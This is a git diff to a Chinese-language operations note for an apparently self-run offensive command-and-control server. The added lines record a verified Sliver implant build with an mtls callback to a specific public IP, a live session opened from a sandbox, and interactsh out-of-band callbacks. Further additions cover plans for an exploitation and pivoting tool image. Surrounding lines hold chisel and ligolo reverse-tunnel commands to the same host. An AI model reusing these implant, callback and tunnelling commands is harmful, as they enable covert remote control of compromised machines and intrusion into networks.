@@ -53,8 +53,21 @@ chisel client -:<user>:<pass> --fingerprint <fp> https://45.32.52.156:8443 R:108
 ligolo-agent -connect 45.32.52.156:11601 -ignore-cert
 ```
 
+## 已验证能力（2026-12-26）
+
+- **2G swap 已启用**：`/swapfile`（`/etc/fstab` 持久化，`vm.swappiness=30`）。
+- **Sliver implant 已实测打通**：1 核 1G + swap 下 `generate --mtls 45.32.52.156:8888 --os linux --arch amd64` 编译约 5 分 20 秒，产出 `test-linux`（15MB，本地备份 `...\weapon\test-linux`）。
+  把该 implant 投进 Instabox `work` 沙箱运行后，Sliver 控制台收到 `CONFUSED_SCRAPER` 会话（mtls，来源 151.106.11.90，状态 ALIVE），验证完毕已清理并杀掉会话。
+- **OOB 已可用（公共 interactsh）**：服务器装了 `/opt/arsenal/bin/interactsh-client`，用 `-s oast.pro` 实测 DNS+HTTP 回调均能收到（日志记录到来源 IP）。自有域名 OOB 待 NS 委派：`actibot.net` NS 在 Cloudflare，`qy-quant.com` NS 在 julydns，均需面板权限添加 NS 记录后才能启动 `interactsh-server`。
+- **implant 生成注意事项**：编译期间内存会打到 ~900M + 用 swap，耗时 5 分钟左右；期间别做其它重活。`test-linux` 生成命令见上方 console 示例（替换文件名即可）。
+
+## 待办
+
+- **工具面镜像**：`docker/Dockerfile.arsenal` 已写好（基于 `hexstrike-kali:v6-full` 补 exploitation/password/forensics/pivot/OOB 工具），但在 Instabox 沙箱 `/data` 只剩 5.3G 时 `docker build` 报 `no space left on device` 失败（已清理 build cache）。需要扩容 `/data`（`instabox resize`）或删掉不用的旧镜像后重试构建。
+- **自有域名 OOB**：在 Cloudflare / julydns 面板给 `oob.<domain>` 添加 NS 指向 45.32.52.156，再启动 `interactsh-server -d oob.<domain> -ip 45.32.52.156 -t <token>`。
+
 ## 已知限制
 
-- 1C1G：Sliver 服务空载仅 ~40MB，但在本机执行 `generate`（garble 混淆编译）会打满内存，需改用 2G+ 机器或加 swap。
+- 1C1G：Sliver 服务空载仅 ~40MB；`generate` 需依赖 2G swap 且耗时 ~5 分钟。
 - 原 `frp.actibot.net` / 云电脑 `wuying-exit` 隧道已随旧 frps 配置清理；如需恢复，在云电脑用新版 frpc + 新 token 重连 45.32.52.156:7000。
-- interactsh 未启动：需要把自有域名的 NS 指向本机后再执行 `interactsh-server -d <domain> -ip 45.32.52.156 -t <token>`。
+- interactsh-server 未启动：等自有域名 NS 委派后再启用（公共 `oast.pro` 已可作临时替代）。
